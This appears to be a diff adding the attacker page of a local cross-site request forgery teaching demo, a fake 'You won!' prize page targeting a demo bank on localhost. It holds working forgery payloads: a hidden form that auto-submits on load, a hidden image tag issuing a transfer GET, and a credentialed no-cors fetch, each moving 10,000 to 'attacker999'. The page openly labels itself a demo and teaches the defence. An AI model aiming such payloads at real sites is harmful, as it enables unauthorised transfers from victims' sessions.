@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>You Won! Claim Your Reward</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Geist:wght@400;500;600&family=Geist+Mono:wght@400;500&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/styles.css">
+</head>
+<body>
+  <div class="page">
+    <div class="evil-header">
+      <p class="eyebrow caption-mono">evil.localhost — nothing here is real</p>
+      <h1 class="display-lg">🎉 You won!</h1>
+      <p class="body-md">Claim your reward below. (Open the bank tab at <code>http://bank.localhost:4001</code> first, in the same browser, so it has an active session to attack.)</p>
+    </div>
+
+    <div class="tabs">
+      <button class="tab-btn active" id="btn-tab1" onclick="showTab('tab1')">Hidden form auto-submit</button>
+      <button class="tab-btn" id="btn-tab2" onclick="showTab('tab2')">Image tag GET</button>
+      <button class="tab-btn" id="btn-tab3" onclick="showTab('tab3')">Fetch (no-cors)</button>
+    </div>
+
+    <!-- Tab 1: hidden auto-submitting form -->
+    <div class="tab-panel active card" id="tab1">
+      <h2 class="display-sm">Hidden form, auto-submits on load</h2>
+      <p class="body-md">Targets a hidden iframe so this page never navigates away — in a real attack the form would just as easily target the visible top window.</p>
+      <p class="code-label vuln">Exact source on this page</p>
+      <div class="source-block"><pre id="formSource"></pre></div>
+      <button class="btn btn-primary" onclick="fireFormAttack()">Fire attack manually</button>
+      <p class="hint body-sm">Check the bank tab's balance — if it dropped by 10,000, the attack worked.</p>
+    </div>
+
+    <!-- Tab 2: img tag GET -->
+    <div class="tab-panel card" id="tab2">
+      <h2 class="display-sm">Image tag pointed at a state-changing GET</h2>
+      <p class="code-label vuln">Exact source on this page</p>
+      <div class="source-block"><pre>&lt;img src="http://bank.localhost:4001/transfer?to=attacker999&amp;amount=10000"&gt;</pre></div>
+      <img src="http://bank.localhost:4001/transfer?to=attacker999&amount=10000" style="display:none" id="attackImg">
+      <p class="body-md">This single line fires the instant the page renders — no click, no JavaScript, no auto-submit script needed.</p>
+      <div class="result-panel result-blocked" style="background:var(--warning-soft); border-color:var(--warning); color:var(--warning-deep);">GET should never change state. Any &lt;img&gt;, &lt;link&gt;, or browser prefetch can trigger a GET — there's no way to "ask permission" first.</div>
+    </div>
+
+    <!-- Tab 3: fetch no-cors -->
+    <div class="tab-panel card" id="tab3">
+      <h2 class="display-sm">fetch() with mode: 'no-cors'</h2>
+      <p class="code-label vuln">Exact code on this page</p>
+      <div class="source-block"><pre>fetch('http://bank.localhost:4001/transfer', {
+  method: 'POST',
+  mode: 'no-cors',
+  credentials: 'include',
+  headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+  body: 'to_account=attacker999&amount=10000'
+});</pre></div>
+      <button class="btn btn-primary" onclick="fireFetchAttack()">Fire attack</button>
+      <div class="result-panel result-idle" id="fetchResult">Not fired yet.</div>
+      <p class="hint body-sm">With <code>no-cors</code>, the browser sends the request and attaches cookies regardless of whether the bank sends CORS headers back — it just refuses to let this page read the response. Check the bank tab's balance to see if it actually worked.</p>
+    </div>
+  </div>
+
+  <!-- The real attack for Tab 1: hidden iframe target keeps this page from navigating away -->
+  <iframe name="hiddenFrame" style="display:none"></iframe>
+  <form id="attackForm" method="POST" action="http://bank.localhost:4001/transfer" target="hiddenFrame">
+    <input type="hidden" name="to_account" value="attacker999">
+    <input type="hidden" name="amount" value="10000">
+  </form>
+
+  <script>
+    document.getElementById('formSource').textContent =
+document.getElementById('attackForm').outerHTML
+  .replace('<form', '\n<form')
+  .replace(/></g, '>\n<');
+
+    function showTab(id) {
+      document.querySelectorAll('.tab-panel').forEach(p => p.classList.remove('active'));
+      document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+      document.getElementById(id).classList.add('active');
+      document.getElementById('btn-' + id).classList.add('active');
+    }
+
+    function fireFormAttack() {
+      document.getElementById('attackForm').submit();
+    }
+
+    function fireFetchAttack() {
+      const panel = document.getElementById('fetchResult');
+      panel.className = 'result-panel result-idle';
+      panel.textContent = 'Sending...';
+      fetch('http://bank.localhost:4001/transfer', {
+        method: 'POST',
+        mode: 'no-cors',
+        credentials: 'include',
+        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+        body: 'to_account=attacker999&amount=10000'
+      }).then(() => {
+        panel.className = 'result-panel result-idle';
+        panel.textContent = 'Request sent. Response is unreadable on purpose (mode: "no-cors") — switch to the bank tab to see whether the balance actually changed.';
+      }).catch((err) => {
+        panel.className = 'result-panel result-blocked';
+        panel.textContent = 'Request failed to send: ' + err.message;
+      });
+    }
+
+    // Auto-fire the moment this page loads, just like a real prize page would.
+    fireFormAttack();
+  </script>
+</body>
+</html>
